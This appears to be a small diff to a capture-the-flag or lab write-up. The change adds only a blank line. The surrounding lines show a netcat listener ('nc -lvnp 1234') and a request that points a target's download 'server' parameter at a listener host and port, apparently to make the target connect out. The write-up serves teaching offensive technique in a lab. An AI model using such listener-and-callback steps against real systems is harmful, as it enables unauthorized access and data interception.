@@ -70,6 +70,7 @@ Start Netcat
 nc -lvnp 1234
 ```
 http Visit
+
 You can see the perameter go to inspect(Q) of website page and click the Downloads options of website page and refresh the inspect(Q) then you will see the perameter
 ```bash
 http://10.48.177.46/download?server=192.168.128.231:1234&id=75482342
